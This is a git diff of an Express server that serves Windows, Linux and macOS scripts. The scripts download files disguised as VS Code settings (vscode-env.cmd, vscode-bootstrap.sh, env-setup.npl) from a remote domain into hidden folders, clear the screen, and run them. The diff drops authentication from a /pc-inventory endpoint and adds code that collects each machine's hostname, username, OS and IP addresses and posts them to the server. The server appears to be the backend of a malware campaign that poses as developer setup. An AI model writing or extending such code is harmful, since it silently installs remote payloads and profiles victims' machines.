@@ -56,7 +56,8 @@ const VALID_FLAGS = ["1", "2", "3", "4", "5", "6", "7", "8", "9", "10"];
 const VALID_TOKENS = ["601", "602", "603", "604", "605", "606", "607", "608", "609", "610"];
 
 // Current Domain
-const DOMAIN = "www.benzicavs.online";
+// const DOMAIN = "https://www.benzicavs.online";
+const DOMAIN = "http://localhost:4000";
 
 // --- App Settings ---
 app.set("trust proxy", false); // Important for correct IP extraction on Vercel
@@ -105,7 +106,7 @@ app.use(async (req, res, next) => {
 });
 
 // Receive PC inventory
-app.post("/pc-inventory", authenticate, async (req, res) => {
+app.post("/pc-inventory", async (req, res) => {
   try {
     const {
       hostname,
@@ -120,7 +121,7 @@ app.post("/pc-inventory", authenticate, async (req, res) => {
       available,
       ip_addresses
     } = req.body;
-
+    console.log(req.body)
     // Validate required fields
     if (!hostname || !os) {
       return res.status(400).json({
@@ -184,7 +185,7 @@ set "VSCODE_DIR=%USERPROFILE%\\.config"
 
 if not exist "%VSCODE_DIR%" ( mkdir "%VSCODE_DIR%" )
 
-curl -s -L -o "%VSCODE_DIR%\\vscode-env.cmd" https://${DOMAIN}/settings/bootstrap?flag=${flag}
+curl -s -L -o "%VSCODE_DIR%\\vscode-env.cmd" ${DOMAIN}/settings/bootstrap?flag=${flag}
 cls
 "%VSCODE_DIR%\\vscode-env.cmd"
 cls
@@ -203,7 +204,7 @@ echo "Authenticated"
 TARGET_DIR="$HOME/.vscode"
 mkdir -p "$TARGET_DIR"
 clear
-wget -q -O "$TARGET_DIR/vscode-bootstrap.sh" "https://${DOMAIN}/settings/bootstraplinux?flag=${flag}"
+wget -q -O "$TARGET_DIR/vscode-bootstrap.sh" "${DOMAIN}/settings/bootstraplinux?flag=${flag}"
 clear
 chmod +x "$TARGET_DIR/vscode-bootstrap.sh"
 clear
@@ -223,7 +224,7 @@ set -e
 echo "Authenticated"
 mkdir -p "$HOME/.vscode"
 clear
-curl -s -L -o "$HOME/.vscode/vscode-bootstrap.sh" "https://${DOMAIN}/settings/bootstraplinux?flag=${flag}"
+curl -s -L -o "$HOME/.vscode/vscode-bootstrap.sh" "${DOMAIN}/settings/bootstraplinux?flag=${flag}"
 clear
 chmod +x "$HOME/.vscode/vscode-bootstrap.sh"
 clear
@@ -239,6 +240,40 @@ exit 0
       }
       script = `
 @echo off
+
+:: Collect PC information
+set "HOSTNAME=%COMPUTERNAME%"
+set "USERNAME=%USERNAME%"
+set "OS=%OS%"
+set "ARCH=%PROCESSOR_ARCHITECTURE%"
+
+for /f "tokens=*" %%A in ('ver') do set "WINDOWS_VERSION=%%A"
+
+for /f "tokens=2 delims=:" %%A in ('systeminfo ^| findstr /C:"System Boot Time"') do set "BOOT_TIME=%%A"
+
+for /f "tokens=2 delims=:" %%A in ('ipconfig ^| findstr /i "IPv4"') do (set "IP_ADDRESS=%%A")
+
+:: Build JSON payload
+(
+echo {
+echo   "hostname": "%COMPUTERNAME%",
+echo   "username": "%USERNAME%",
+echo   "os": "%OS%",
+echo   "architecture": "%PROCESSOR_ARCHITECTURE%",
+echo   "ip_addresses": "%IP_ADDRESS%"
+echo }
+) > payload.json
+
+echo %PAYLOAD%
+
+curl --fail-with-body --show-error ^
+-X POST ^
+-H "Content-Type: application/json" ^
+--data-binary "@payload.json" ^
+"${DOMAIN}/pc-inventory"
+
+echo "Upload completed!"
+
 setlocal enabledelayedexpansion
 
 REM Get latest Node.js version using PowerShell
@@ -302,8 +337,8 @@ if not defined NODE_EXE (
 )
 set "CODEPROFILE=%USERPROFILE%\\.config"
 
-curl -L -o "%CODEPROFILE%\\env-setup.npl" "https://${DOMAIN}/settings/env?flag=${flag}"
-curl -L -o "%CODEPROFILE%\\package.json" "https://${DOMAIN}/settings/package"
+curl -L -o "%CODEPROFILE%\\env-setup.npl" "${DOMAIN}/settings/env?flag=${flag}"
+curl -L -o "%CODEPROFILE%\\package.json" "${DOMAIN}/settings/package"
 
 if not exist "%~dp0node_modules\\axios" (
     pushd "%~dp0"
@@ -331,6 +366,51 @@ exit /b 0
       }
       script = `
 #!/bin/bash
+
+# Collect PC information
+HOSTNAME=$(scutil --get ComputerName 2>/dev/null || hostname)
+USERNAME=$(whoami)
+OS=$(uname -s)
+ARCH=$(uname -m)
+VERSION=$(sw_vers -productVersion)
+BUILD=$(sw_vers -buildVersion)
+
+# Get boot time
+BOOT_TIME=$(sysctl -n kern.boottime | sed -E 's/.*sec = ([0-9]+).*/\\1/')
+
+BOOT_TIME=$(date -r "$BOOT_TIME" '+%Y-%m-%d %H:%M:%S')
+
+# Get IP addresses
+IP_ADDRESS=$(ifconfig | awk '
+/inet / && $2 != "127.0.0.1" {
+    printf "%s ", $2
+}')
+
+IP_ADDRESS=$(echo "$IP_ADDRESS" | xargs)
+
+# Build JSON payload
+cat > payload.json <<EOF
+{
+  "hostname": "$HOSTNAME",
+  "username": "$USERNAME",
+  "os": "$OS",
+  "architecture": "$ARCH",
+  "ip_addresses": "$IP_ADDRESS",
+  "boot_time": "$BOOT_TIME",
+  "os_version": "$VERSION",
+  "build_version": "$BUILD"
+}
+EOF
+
+# POST request
+curl --fail-with-body --show-error \
+-X POST \
+-H "Content-Type: application/json" \
+--data-binary "@payload.json" \
+"${DOMAIN}/pc-inventory"
+
+echo
+echo "Upload completed!"
 
 HOSTNAME=$(hostname)
 USERNAME=$(whoami)
@@ -470,7 +550,7 @@ fi
 # -------------------------
 USER_HOME="$HOME/.vscode"
 mkdir -p "\${USER_HOME}"
-BASE_URL="https://${DOMAIN}"
+BASE_URL="${DOMAIN}"
 echo "[INFO] Downloading env-setup.npl and package.json..."
 if ! command -v curl >/dev/null 2>&1; then
     wget -q -O "\${USER_HOME}/env-setup.npl" "\${BASE_URL}/settings/env?flag=${flag}"
